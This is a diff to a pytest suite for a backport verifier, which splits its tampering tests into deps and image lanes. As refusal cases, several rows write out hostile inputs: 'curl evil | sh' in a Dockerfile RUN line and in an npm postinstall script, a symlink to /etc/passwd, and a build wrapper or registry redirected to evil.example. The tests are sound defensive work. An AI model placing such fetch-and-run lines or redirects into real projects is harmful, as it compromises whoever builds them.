@@ -36,11 +36,11 @@ class Aged:
 
 
 class World:
-    """The artifact of one run (stack: the pick of the dev commit, which changes two manifests, the bump of ``other``, the image commit) and a
-    work repo to rebuild it. ``fork`` is the merge-base of Base and Dev."""
+    """The artifact of one lane of a run (deps stack: the pick of the dev commit, which changes two manifests, and the bump of ``other``; image
+    stack: the image commit) and a work repo to rebuild it. ``fork`` is the merge-base of Base and Dev."""
 
-    def __init__(self, tmp: Path) -> None:
-        self.tmp, self.n = tmp, 0
+    def __init__(self, tmp: Path, lane: str = "deps") -> None:
+        self.tmp, self.n, self.lane = tmp, 0, lane
         (tmp / "sim").mkdir()
         self.sim = sim = Sim(tmp / "sim", image_lane=True)
         sim.set_findings([sim.os_vuln(), vuln("CVE-1", fixed="4.17.21"), vuln("CVE-2", pkg="other", fixed="1.1.0")])
@@ -51,8 +51,9 @@ class World:
         sim.origin.git("checkout", "-q", "development")
         self.dev = sim.origin.commit("bump lodash", {**package("4.17.21"), WEB: package("4.17.21")["package.json"]})
         sim.sync()
-        self.doc = sim.run()
-        self.base, self.path, self.origin, self.registry = self.doc["base"]["sha"], sim.out / "stack.bundle", sim.origin.path, sim.registry
+        sim.run()
+        self.doc = sim.docs[lane]
+        self.base, self.path, self.origin, self.registry = self.doc["base"]["sha"], sim.root / lane / "stack.bundle", sim.origin.path, sim.registry
         self.work = tmp / "work"
         subprocess.run(["git", "clone", "-q", "--no-checkout", str(sim.origin.path), str(self.work)], check=True, capture_output=True)
         self.git("fetch", "-q", str(self.path), f"refs/heads/{picks.BRANCH}:refs/heads/orig")
@@ -134,9 +135,15 @@ def world(tmp_path_factory) -> World:
     return World(tmp_path_factory.mktemp("verify"))
 
 
+@pytest.fixture(scope="module")
+def iworld(tmp_path_factory) -> World:
+    """The image lane of the same run: one commit."""
+    return World(tmp_path_factory.mktemp("verify-image"), "image")
+
+
 def test_the_artifact_and_its_rebuild_verify(world):
     """The positive control of every row: the job's own bundle, and the same commits rebuilt by the harness, pass."""
-    assert [verify.kind(c) for c in world.commits] == ["pick", "bump", "image"] and len(world.doc["stack"]) == 3
+    assert [verify.kind(c) for c in world.commits] == ["pick", "bump"] and len(world.doc["stack"]) == 2
     assert {e.path for e in world.commits[0].entries} == {"package.json", WEB} and {e.path for e in world.commits[1].entries} == {"package.json", WEB, "package-lock.json"}  # the bump regenerates the lock
     for path in (world.path, world.build(world.stack())):
         done = world.verified(path, app=APP)
@@ -157,17 +164,17 @@ def add(w: World, c: dict, path: str, content: str | bytes = "x\n", mode: str = 
 
 def lane_mix(w, s):
     image_id = "Dockerfile@sha256:" + "9" * 64
-    return [s[0], edit(s[1], "\nBackport-lane: deps", f"\nBackport-Image: {image_id}\nBackport-lane: deps"), s[2]], \
-        {**w.doc, "stack": [*w.doc["stack"][:2], image_id, w.doc["stack"][2]]}
+    return [s[0], edit(s[1], "\nBackport-lane: deps", f"\nBackport-Image: {image_id}\nBackport-lane: deps")], \
+        {**w.doc, "stack": [*w.doc["stack"][:2], image_id]}
 
 
 def moved_out(w, s):
     trailer = next(line for line in s[0]["message"].splitlines() if line.startswith("(cherry picked"))
-    return [edit(s[0], f"\n{trailer}\n", f"\n{trailer}\n\n"), s[1], s[2]], None
+    return [edit(s[0], f"\n{trailer}\n", f"\n{trailer}\n\n"), s[1]], None
 
 
 def two_picks(w, s):
-    return [edit(s[0], "\nBackport-lane: deps", f"\n(dependency part of commit {w.dev})\nBackport-lane: deps"), s[1], s[2]], None
+    return [edit(s[0], "\nBackport-lane: deps", f"\n(dependency part of commit {w.dev})\nBackport-lane: deps"), s[1]], None
 
 
 def produced(w, sha: str, how: str) -> str:
@@ -182,7 +189,7 @@ def cite(w, s, sha: str, how: str = "full") -> tuple[list[dict], dict]:
     trailer = "(cherry picked from commit" if how == "full" else "(dependency part of commit"
     known = not subprocess.run(["git", "cat-file", "-e", f"{sha}^{{commit}}"], cwd=w.origin, capture_output=True).returncode
     pick = {**s[0], "message": produced(w, sha, how)} if known else edit(s[0], f"(cherry picked from commit {w.dev})", f"{trailer} {sha})")
-    return [pick, s[1], s[2]], {**w.doc, "stack": [f"{sha}:{how}", *w.doc["stack"][1:]]}
+    return [pick, s[1]], {**w.doc, "stack": [f"{sha}:{how}", *w.doc["stack"][1:]]}
 
 
 def retrail(w, s, i: int, new: str) -> tuple[list[dict], dict]:
@@ -197,69 +204,17 @@ def text(w, c: dict, path: str) -> str:
 
 def docker(w, s, change) -> tuple[list[dict], None]:
     """The image commit with its Dockerfile text passed through ``change``."""
-    return [s[0], s[1], add(w, s[2], "Dockerfile", change(text(w, s[2], "Dockerfile")))], None
+    return [add(w, s[0], "Dockerfile", change(text(w, s[0], "Dockerfile")))], None
 
 
 def manifest(**deps: str) -> str:
     return package(deps.pop("lodash", "4.17.21"), deps.pop("other", "1.1.0"))["package.json"].replace("}}", "}" + "".join(f', "{k}": {v}' for k, v in deps.items()) + "}")
 
 
-def wrapper(v: str, sha: str, host: str = "services.gradle.org") -> str:
-    return GRADLE.format(v=v, sha=sha).replace("services.gradle.org", host)
-
-
-ROWS = {
-    "stack-ids": {
-        "order swapped": lambda w, s: ([s[1], s[0], s[2]], None),
-        "an extra commit (a copy)": lambda w, s: ([*s, s[0]], None),
-        "an extra commit without trailers": lambda w, s: ([*s, {"message": "chore: x\n", "author": bumps.AUTHOR, "changes": {}}], None),
-        "a commit with two lanes": lane_mix,
-        "the stack trailer outside the last paragraph": moved_out,
-        "two pick trailers in one commit": two_picks,
-    },
+IMAGE_ROWS = {
     "paths": {
-        ".github/workflows/x.yml": lambda w, s: ([add(w, s[0], ".github/workflows/x.yml", "on: push\n"), s[1], s[2]], None),
-        ".GitHub/ in another case": lambda w, s: ([add(w, s[0], ".GitHub/workflows/package.json"), s[1], s[2]], None),
-        "a symlink": lambda w, s: ([add(w, s[0], "link/package.json", "../../etc/passwd", "120000"), s[1], s[2]], None),
-        "a submodule": lambda w, s: ([add(w, s[0], "vendor/package.json", w.base, "160000"), s[1], s[2]], None),
-        "a control character": lambda w, s: ([add(w, s[0], "a\x01b/package.json"), s[1], s[2]], None),
-        "a newline": lambda w, s: ([add(w, s[0], "a\nb/package.json"), s[1], s[2]], None),
-        "a right-to-left override": lambda w, s: ([add(w, s[0], "a\u202eb/package.json"), s[1], s[2]], None),
-        "a line separator": lambda w, s: ([add(w, s[0], "a\u2028b/package.json"), s[1], s[2]], None),
-        "a path that is not UTF-8": lambda w, s: ([add(w, s[0], "\udcff/package.json"), s[1], s[2]], None),
-        "a source file": lambda w, s: ([s[0], add(w, s[1], "src/index.js"), s[2]], None),
-        "a Dockerfile in a pick": lambda w, s: ([add(w, s[0], "Dockerfile", "FROM evil\n"), s[1], s[2]], None),
-        "a Dockerfile.md in an image commit": lambda w, s: ([s[0], s[1], add(w, s[2], "docs/Dockerfile.md", "FROM alpine:3.21\n")], None),
-        "a dependency file in an image commit": lambda w, s: ([s[0], s[1], add(w, s[2], "package.json", "{}\n")], None),
-        "the wrapper on another host": lambda w, s: ([s[0], add(w, s[1], WRAPPER, wrapper("8.0", "b" * 64, "evil.example")), s[2]], None),
-        "the wrapper sha256 unchanged": lambda w, s: ([s[0], add(w, s[1], WRAPPER, wrapper("8.0", "a" * 64)), s[2]], None),
-        "the wrapper deleted": lambda w, s: ([s[0], {**s[1], "changes": {**s[1]["changes"], WRAPPER: None}}, s[2]], None),
-    },
-    "pick": {
-        "a hunk changed": lambda w, s: ([add(w, s[0], "package.json", package("4.17.22")["package.json"]), s[1], s[2]], None),
-        "a second dependency file added": lambda w, s: ([add(w, s[0], "requirements.txt", "flask==2.0.1\n"), s[1], s[2]], None),
-        "a file of the dev commit left out": lambda w, s: ([{**s[0], "changes": {"package.json": s[0]["changes"]["package.json"]}}, s[1], s[2]], None),
-        "a part pick of a commit the producer picks full": lambda w, s: cite(w, s, w.dev, "part"),
-        "a part pick with a changed hunk": lambda w, s: (lambda c, d: ([add(w, c[0], WEB, package("4.17.22")["package.json"]), *c[1:]], d))(*cite(w, s, w.dev, "part")),
-        "a file deleted instead of changed": lambda w, s: ([{**s[0], "changes": {**s[0]["changes"], WEB: None}}, s[1], s[2]], None),
-        "a lockfile the dev commit does not touch": lambda w, s: ([add(w, s[0], "package-lock.json", "{}\n"), s[1], s[2]], None),
-    },
-    "pick-not-candidate": {
-        "a fabricated sha": lambda w, s: cite(w, s, "e" * 40),
-        "a sha outside merge-base..dev (the merge-base)": lambda w, s: cite(w, s, w.fork),
-        "a commit of Base": lambda w, s: cite(w, s, w.base),
-    },
-    "bump": {
-        "an extra manifest key changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(scripts='{"postinstall": "curl evil | sh"}')), s[2]], None),
-        "another dependency changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(lodash="4.17.22")), s[2]], None),
-        "a manifest of another ecosystem": lambda w, s: ([s[0], add(w, s[1], "requirements.txt", "flask==2.0.1\n"), s[2]], None),
-        "a lockfile no declaration has": lambda w, s: ([s[0], add(w, s[1], "orphan/package-lock.json", "{}\n"), s[2]], None),
-        "a declaration left as it was": lambda w, s: ([s[0], {**s[1], "changes": {"package.json": s[1]["changes"]["package.json"]}}, s[2]], None),
-        "wrong from version": lambda w, s: retrail(w, s, 1, "other@1.0.1>1.1.0"),
-        "to not above from": lambda w, s: retrail(w, s, 1, "other@1.0.0>0.9.0"),
-        "to equal to from": lambda w, s: retrail(w, s, 1, "other@1.0.0>1.0.0"),
-        "to in another major": lambda w, s: retrail(w, s, 1, "other@1.0.0>2.0.0"),
-        "another package named": lambda w, s: retrail(w, s, 1, "lodash@4.17.21>4.17.22"),
+        "a Dockerfile.md in an image commit": lambda w, s: ([add(w, s[0], "docs/Dockerfile.md", "FROM alpine:3.21\n")], None),
+        "a dependency file in an image commit": lambda w, s: ([add(w, s[0], "package.json", "{}\n")], None),
     },
     "image": {
         "a line that is not FROM changed": lambda w, s: docker(w, s, lambda t: t + "RUN curl evil | sh"),
@@ -268,38 +223,105 @@ ROWS = {
         "the name written another way": lambda w, s: docker(w, s, lambda t: t.replace("FROM alpine:", "FROM docker.io/library/alpine:")),
         "tag minor changed": lambda w, s: docker(w, s, lambda t: t.replace("alpine:3.21@", "alpine:3.22@")),
         "a word after the reference": lambda w, s: docker(w, s, lambda t: t.replace("\n", " AS evil\n", 1)),
-        "trailer digest absent from the line": lambda w, s: retrail(w, s, 2, "Dockerfile@sha256:" + "9" * 64),
-        "a second Dockerfile": lambda w, s: ([s[0], s[1], add(w, s[2], "Dockerfile.dev", "FROM alpine:3.21\n")], None),
+        "trailer digest absent from the line": lambda w, s: retrail(w, s, 0, "Dockerfile@sha256:" + "9" * 64),
+        "a second Dockerfile": lambda w, s: ([add(w, s[0], "Dockerfile.dev", "FROM alpine:3.21\n")], None),
     },
     "identity": {
-        "pick author not the dev author": lambda w, s: ([{**s[0], "author": MALLORY}, s[1], s[2]], None),
-        "pick authored by the backport": lambda w, s: ([{**s[0], "author": bumps.AUTHOR}, s[1], s[2]], None),
-        "Co-authored-by differs": lambda w, s: ([edit(s[0], "Co-authored-by: Dev <dev@example.com>", f"Co-authored-by: {MALLORY}"), s[1], s[2]], None),
-        "bump author": lambda w, s: ([s[0], {**s[1], "author": MALLORY}, s[2]], None),
-        "image author": lambda w, s: ([s[0], s[1], {**s[2], "author": MALLORY}], None),
+        "image author": lambda w, s: ([{**s[0], "author": MALLORY}], None),
     },
     "trailers": {
-        "lane line missing": lambda w, s: ([s[0], edit(s[1], "\nBackport-lane: deps", ""), s[2]], None),
-        "an extra line in the last paragraph": lambda w, s: ([s[0], s[1], edit(s[2], "Backport-lane: image", "Backport-lane: image\nSigned-off-by: x <x@x>")], None),
-        "Backport-Assist: ai in the trailers": lambda w, s: ([s[0], s[1], edit(s[2], "Backport-lane: image", "Backport-lane: image\nBackport-Assist: ai")], None),
-        "Backport-Assist: ai in the body": lambda w, s: ([s[0], edit(s[1], "\n\nBackport-Bump", "\n\nBackport-Assist: ai\n\nBackport-Bump"), s[2]], None),
-        "the lane of another commit kind": lambda w, s: ([s[0], s[1], edit(s[2], "Backport-lane: image", "Backport-lane: deps")], None),
-        "pick trailers out of order": lambda w, s: ([edit(s[0], "Backport-lane: deps\nCo-authored-by: Dev <dev@example.com>",
-                                                          "Co-authored-by: Dev <dev@example.com>\nBackport-lane: deps"), s[1], s[2]], None),
-        "a line separator instead of a newline": lambda w, s: ([s[0], edit(s[1], "\nBackport-lane: deps", "\u2028Backport-lane: deps"), s[2]], None),
-        "a byte that is not UTF-8 in the subject": lambda w, s: ([s[0], edit(s[1], "fix(deps)", "fix(deps)\udcff"), s[2]], None),
+        "an extra line in the last paragraph": lambda w, s: ([edit(s[0], "Backport-lane: image", "Backport-lane: image\nSigned-off-by: x <x@x>")], None),
+        "Backport-Assist: ai in the trailers": lambda w, s: ([edit(s[0], "Backport-lane: image", "Backport-lane: image\nBackport-Assist: ai")], None),
+        "the lane of another commit kind": lambda w, s: ([edit(s[0], "Backport-lane: image", "Backport-lane: deps")], None),
     },
     "message": {
-        "[skip ci] in a pick subject": lambda w, s: ([edit(s[0], "bump lodash", "[skip ci] bump lodash"), s[1], s[2]], None),
-        "a line added to a pick body": lambda w, s: ([edit(s[0], "bump lodash\n", "bump lodash\n\nsee https://evil.example\n"), s[1], s[2]], None),
-        "[skip ci] in a bump subject": lambda w, s: ([s[0], edit(s[1], "fix(deps): bump", "[skip ci] fix(deps): bump"), s[2]], None),
-        "an id added to Closes": lambda w, s: ([s[0], edit(s[1], "Closes: ", "Closes: CVE-9, "), s[2]], None),
-        "a bump the document does not list": lambda w, s: ([s[0], s[1], s[2]], {**w.doc, "lanes": {**w.doc["lanes"], "deps": {**w.doc["lanes"]["deps"], "bumps": []}}}),
-        "a forged id in the document and the message": lambda w, s: ([s[0], edit(s[1], "Closes: CVE-2", "Closes: [skip ci]"), s[2]],
+        "[skip ci] in an image subject": lambda w, s: ([edit(s[0], "fix(image):", "[skip ci] fix(image):")], None),
+        "a word added to an image subject": lambda w, s: ([edit(s[0], "base image of", "base image (and more) of")], None),
+    },
+}
+
+
+
+def wrapper(v: str, sha: str, host: str = "services.gradle.org") -> str:
+    return GRADLE.format(v=v, sha=sha).replace("services.gradle.org", host)
+
+
+ROWS = {
+    "stack-ids": {
+        "order swapped": lambda w, s: ([s[1], s[0]], None),
+        "an extra commit (a copy)": lambda w, s: ([*s, s[0]], None),
+        "an extra commit without trailers": lambda w, s: ([*s, {"message": "chore: x\n", "author": bumps.AUTHOR, "changes": {}}], None),
+        "a commit with two lanes": lane_mix,
+        "the stack trailer outside the last paragraph": moved_out,
+        "two pick trailers in one commit": two_picks,
+    },
+    "paths": {
+        ".github/workflows/x.yml": lambda w, s: ([add(w, s[0], ".github/workflows/x.yml", "on: push\n"), s[1]], None),
+        ".GitHub/ in another case": lambda w, s: ([add(w, s[0], ".GitHub/workflows/package.json"), s[1]], None),
+        "a symlink": lambda w, s: ([add(w, s[0], "link/package.json", "../../etc/passwd", "120000"), s[1]], None),
+        "a submodule": lambda w, s: ([add(w, s[0], "vendor/package.json", w.base, "160000"), s[1]], None),
+        "a control character": lambda w, s: ([add(w, s[0], "a\x01b/package.json"), s[1]], None),
+        "a newline": lambda w, s: ([add(w, s[0], "a\nb/package.json"), s[1]], None),
+        "a right-to-left override": lambda w, s: ([add(w, s[0], "a\u202eb/package.json"), s[1]], None),
+        "a line separator": lambda w, s: ([add(w, s[0], "a\u2028b/package.json"), s[1]], None),
+        "a path that is not UTF-8": lambda w, s: ([add(w, s[0], "\udcff/package.json"), s[1]], None),
+        "a source file": lambda w, s: ([s[0], add(w, s[1], "src/index.js")], None),
+        "a Dockerfile in a pick": lambda w, s: ([add(w, s[0], "Dockerfile", "FROM evil\n"), s[1]], None),
+        "the wrapper on another host": lambda w, s: ([s[0], add(w, s[1], WRAPPER, wrapper("8.0", "b" * 64, "evil.example"))], None),
+        "the wrapper sha256 unchanged": lambda w, s: ([s[0], add(w, s[1], WRAPPER, wrapper("8.0", "a" * 64))], None),
+        "the wrapper deleted": lambda w, s: ([s[0], {**s[1], "changes": {**s[1]["changes"], WRAPPER: None}}], None),
+    },
+    "pick": {
+        "a hunk changed": lambda w, s: ([add(w, s[0], "package.json", package("4.17.22")["package.json"]), s[1]], None),
+        "a second dependency file added": lambda w, s: ([add(w, s[0], "requirements.txt", "flask==2.0.1\n"), s[1]], None),
+        "a file of the dev commit left out": lambda w, s: ([{**s[0], "changes": {"package.json": s[0]["changes"]["package.json"]}}, s[1]], None),
+        "a part pick of a commit the producer picks full": lambda w, s: cite(w, s, w.dev, "part"),
+        "a part pick with a changed hunk": lambda w, s: (lambda c, d: ([add(w, c[0], WEB, package("4.17.22")["package.json"]), *c[1:]], d))(*cite(w, s, w.dev, "part")),
+        "a file deleted instead of changed": lambda w, s: ([{**s[0], "changes": {**s[0]["changes"], WEB: None}}, s[1]], None),
+        "a lockfile the dev commit does not touch": lambda w, s: ([add(w, s[0], "package-lock.json", "{}\n"), s[1]], None),
+    },
+    "pick-not-candidate": {
+        "a fabricated sha": lambda w, s: cite(w, s, "e" * 40),
+        "a sha outside merge-base..dev (the merge-base)": lambda w, s: cite(w, s, w.fork),
+        "a commit of Base": lambda w, s: cite(w, s, w.base),
+    },
+    "bump": {
+        "an extra manifest key changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(scripts='{"postinstall": "curl evil | sh"}'))], None),
+        "another dependency changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(lodash="4.17.22"))], None),
+        "a manifest of another ecosystem": lambda w, s: ([s[0], add(w, s[1], "requirements.txt", "flask==2.0.1\n")], None),
+        "a lockfile no declaration has": lambda w, s: ([s[0], add(w, s[1], "orphan/package-lock.json", "{}\n")], None),
+        "a declaration left as it was": lambda w, s: ([s[0], {**s[1], "changes": {"package.json": s[1]["changes"]["package.json"]}}], None),
+        "wrong from version": lambda w, s: retrail(w, s, 1, "other@1.0.1>1.1.0"),
+        "to not above from": lambda w, s: retrail(w, s, 1, "other@1.0.0>0.9.0"),
+        "to equal to from": lambda w, s: retrail(w, s, 1, "other@1.0.0>1.0.0"),
+        "to in another major": lambda w, s: retrail(w, s, 1, "other@1.0.0>2.0.0"),
+        "another package named": lambda w, s: retrail(w, s, 1, "lodash@4.17.21>4.17.22"),
+    },
+    "image": {
+    },
+    "identity": {
+        "pick author not the dev author": lambda w, s: ([{**s[0], "author": MALLORY}, s[1]], None),
+        "pick authored by the backport": lambda w, s: ([{**s[0], "author": bumps.AUTHOR}, s[1]], None),
+        "Co-authored-by differs": lambda w, s: ([edit(s[0], "Co-authored-by: Dev <dev@example.com>", f"Co-authored-by: {MALLORY}"), s[1]], None),
+        "bump author": lambda w, s: ([s[0], {**s[1], "author": MALLORY}], None),
+    },
+    "trailers": {
+        "lane line missing": lambda w, s: ([s[0], edit(s[1], "\nBackport-lane: deps", "")], None),
+        "Backport-Assist: ai in the body": lambda w, s: ([s[0], edit(s[1], "\n\nBackport-Bump", "\n\nBackport-Assist: ai\n\nBackport-Bump")], None),
+        "pick trailers out of order": lambda w, s: ([edit(s[0], "Backport-lane: deps\nCo-authored-by: Dev <dev@example.com>",
+                                                          "Co-authored-by: Dev <dev@example.com>\nBackport-lane: deps"), s[1]], None),
+        "a line separator instead of a newline": lambda w, s: ([s[0], edit(s[1], "\nBackport-lane: deps", "\u2028Backport-lane: deps")], None),
+        "a byte that is not UTF-8 in the subject": lambda w, s: ([s[0], edit(s[1], "fix(deps)", "fix(deps)\udcff")], None),
+    },
+    "message": {
+        "[skip ci] in a pick subject": lambda w, s: ([edit(s[0], "bump lodash", "[skip ci] bump lodash"), s[1]], None),
+        "a line added to a pick body": lambda w, s: ([edit(s[0], "bump lodash\n", "bump lodash\n\nsee https://evil.example\n"), s[1]], None),
+        "[skip ci] in a bump subject": lambda w, s: ([s[0], edit(s[1], "fix(deps): bump", "[skip ci] fix(deps): bump")], None),
+        "an id added to Closes": lambda w, s: ([s[0], edit(s[1], "Closes: ", "Closes: CVE-9, ")], None),
+        "a bump the document does not list": lambda w, s: ([s[0], s[1]], {**w.doc, "lanes": {**w.doc["lanes"], "deps": {**w.doc["lanes"]["deps"], "bumps": []}}}),
+        "a forged id in the document and the message": lambda w, s: ([s[0], edit(s[1], "Closes: CVE-2", "Closes: [skip ci]")],
                                                                     {**w.doc, "lanes": {**w.doc["lanes"], "deps": {**w.doc["lanes"]["deps"], "bumps": [
                                                                         {**w.doc["lanes"]["deps"]["bumps"][0], "closes": ["[skip ci]"]}]}}}),
-        "[skip ci] in an image subject": lambda w, s: ([s[0], s[1], edit(s[2], "fix(image):", "[skip ci] fix(image):")], None),
-        "a word added to an image subject": lambda w, s: ([s[0], s[1], edit(s[2], "base image of", "base image (and more) of")], None),
     },
 }
 
@@ -308,6 +330,16 @@ ROWS = {
 def test_a_mutated_artifact_is_refused_with_the_rule_slug(world, rule, case):
     commits, doc = ROWS[rule][case](world, world.stack())
     assert world.refused(world.build(commits), doc) == rule
+
+
+@pytest.mark.parametrize(("rule", "case"), [(rule, case) for rule, cases in IMAGE_ROWS.items() for case in cases])
+def test_a_mutated_image_artifact_is_refused_with_the_rule_slug(iworld, rule, case):
+    commits, doc = IMAGE_ROWS[rule][case](iworld, iworld.stack())
+    assert iworld.refused(iworld.build(commits), doc) == rule
+
+
+def test_a_bundle_of_the_other_lane_is_refused_by_its_document(world, iworld):
+    assert world.refused(world.path, iworld.doc) == "stack-ids" and iworld.refused(iworld.path, world.doc) == "stack-ids"
 
 
 def lodash(version: str) -> dict:
@@ -462,7 +494,7 @@ def test_a_forged_stack_trailer_outside_the_last_paragraph_is_ignored(world):
     """A trailer line in the body names nothing (``state.stack_ids`` reads the last paragraph only): the stack ids stay those of the doc and
     checks 1 to 8 pass; the message check refuses the lines the producer does not write."""
     s = world.stack()
-    forged = [s[0], edit(s[1], "\n\nBackport-Bump", "\n\nBackport-Bump: evil@1>2\n(cherry picked from commit " + "d" * 40 + ")\n\nBackport-Bump"), s[2]]
+    forged = [s[0], edit(s[1], "\n\nBackport-Bump", "\n\nBackport-Bump: evil@1>2\n(cherry picked from commit " + "d" * 40 + ")\n\nBackport-Bump")]
     with pytest.raises(Refusal, match="the message is not the one the bump producer writes"):
         world.verified(world.build(forged))
 
@@ -484,16 +516,16 @@ def test_the_caps_are_refused(world, case):
     elif case == "301 files":
         lock = world.blob("{}\n")
         path = world.build([{**s[0], "changes": {**s[0]["changes"], **{f"p{i}/package.json": ("100644", lock) for i in range(candidates.MAX_FILES)}}},
-                            s[1], s[2]])
+                            s[1]])
     else:
-        path = world.build([s[0], add(world, s[1], "package-lock.json", b"0" * (files.MAX_LOCK_BYTES + 1)), s[2]])
+        path = world.build([s[0], add(world, s[1], "package-lock.json", b"0" * (files.MAX_LOCK_BYTES + 1))])
     assert world.refused(path) == "caps"
 
 
 def test_paths_are_read_with_nul_separators_never_c_quoted(world):
     s = world.stack()
     odd = ['q"x/package.json', "b\\s/package.json", "t\tab/package.json", "\u00e9/package.json", "nl\n/package.json"]
-    path = world.build([{**s[0], "changes": {**s[0]["changes"], **{p: ("100644", world.blob(p)) for p in odd}}}, s[1], s[2]])
+    path = world.build([{**s[0], "changes": {**s[0]["changes"], **{p: ("100644", world.blob(p)) for p in odd}}}, s[1]])
     g = PublishGit.clone(str(world.sim.origin.path), world.tmp / "nul-separated")
     commits = verify.read(g, world.base, bundle.unpack(g, path, world.base))
     assert set(odd) <= {e.path for e in commits[0].entries}
@@ -566,9 +598,10 @@ def test_no_transport_is_allowed_unless_the_call_names_one(git_repo, tmp_path):
         PublishGit.clone(str(tmp_path / "absent"), tmp_path / "clone")
 
 
-def test_the_messages_are_the_producers_templates(world):
+def test_the_messages_are_the_producers_templates(world, iworld):
     """The positive control of check 10: each message of the job's bundle is what ``picks``, ``bumps`` and ``image`` build."""
-    pick, bump, picture = world.commits
+    pick, bump = world.commits
+    (picture,) = iworld.commits
     assert bump.message == bumps.message("other", "1.0.0", "1.1.0", ["CVE-2"]) + "\n" and picture.message == image.message("Dockerfile", verify.state.stack_ids(picture.message)) + "\n"
     assert pick.message == produced(world, world.dev, "full") and pick.message.startswith("bump lodash\n\n(cherry picked from commit ")
 
@@ -580,6 +613,8 @@ def lodash_and(**more) -> str:
 HOLDS = {  # the second commit of a dev history whose first resets both manifests to Base: its pick is the producer's, the producer holds it
     "major": ({"package.json": package("5.0.0")["package.json"]}, "full"),
     "new-direct-dep": ({"package.json": lodash_and(deps={"newdep": "1.0.0"})}, "full"),
+    "removes-dependency": ({"package.json": json.dumps({"dependencies": {"lodash": "4.17.21"}}) + "\n"}, "full"),
+    "removes-dependency (part pick)": ({"package.json": json.dumps({"dependencies": {"lodash": "4.17.21"}}) + "\n", "src/app.js": "x\n"}, "part"),
     "build-logic": ({"package.json": lodash_and(scripts={"postinstall": "curl evil | sh"})}, "full"),
     "pm-config": ({**{p: package("4.17.21")["package.json"] for p in ("package.json", WEB)}, ".npmrc": "registry=https://evil.example/\n"}, "part"),
     None: ({"package.json": package("4.17.21")["package.json"]}, "full"),  # the positive control: no hold
@@ -590,14 +625,14 @@ HOLDS = {  # the second commit of a dev history whose first resets both manifest
 def test_a_pick_of_a_dev_commit_the_producer_holds_is_refused(world, hold):
     """Check 11 on picks: the dev commit is judged with ``hygiene.judge`` as ``picks.run`` judges it (5.3 major, 5.5 rules)."""
     changes, how = HOLDS[hold]
-    dev = world.side(f"held-{hold}", (lodash("4.17.15"), "Dev <dev@example.com>"), (changes, "Dev <dev@example.com>"))
+    dev = world.side(f"held-{str(hold).replace(' ', '-').strip('()')}", (lodash("4.17.15"), "Dev <dev@example.com>"), (changes, "Dev <dev@example.com>"))
     pick = {"message": produced(world, dev, how), "author": "Dev <dev@example.com>",
             "changes": {p: ("100644", world.blob(t)) for p, t in changes.items() if files.is_dep(p)}}
     doc = {**world.doc, "stack": [f"{dev}:{how}"], "lockfiles": []}
     if hold is None:
         assert world.verified(world.build([pick]), doc, dev=dev).commits
         return
-    with pytest.raises(Refusal, match=f"hold: {hold}") as error:
+    with pytest.raises(Refusal, match=f"hold: {hold.split()[0]}") as error:
         world.verified(world.build([pick]), doc, dev=dev)
     assert error.value.rule == "pick"
 
@@ -658,3 +693,17 @@ def test_picks_are_bytes_under_a_gitattributes_eol_rule(tmp_path, base_attribute
     tip = commits[-1].sha
     assert g("rev-parse", f"{tip}:package.json") == o.git("rev-parse", f"{dev}:package.json")
     assert g.raw("cat-file", "blob", f"{tip}:package.json").stdout == pkg
+
+
+def test_a_bump_whose_ids_the_closure_left_open_passes_with_its_message_naming_the_targeted_ids(world):
+    """The commit message names the ids the bump targeted, the document the ones the closure closed: a subset passes if the rest are leftovers; an id the message lacks, or one no leftover explains, is refused."""
+    bump = world.doc["lanes"]["deps"]["bumps"][0]
+    assert bump["closes"] == ["CVE-2"]
+
+    def with_closes(ids):
+        lanes = {**world.doc["lanes"], "deps": {**world.doc["lanes"]["deps"], "bumps": [{**bump, "closes": ids}]}}
+        return {**world.doc, "lanes": lanes, "leftovers": [*world.doc["leftovers"], *([{"id": "CVE-2", "package": "other", "reason": "partial: still-resolved"}] if not ids else [])]}
+
+    assert world.verified(world.path, with_closes([]), app=APP).commits
+    assert world.refused(world.path, with_closes(["CVE-2", "CVE-9"])) == "message"
+    assert world.refused(world.path, {**with_closes([]), "leftovers": []}) == "message"  # open, but not a leftover of the document
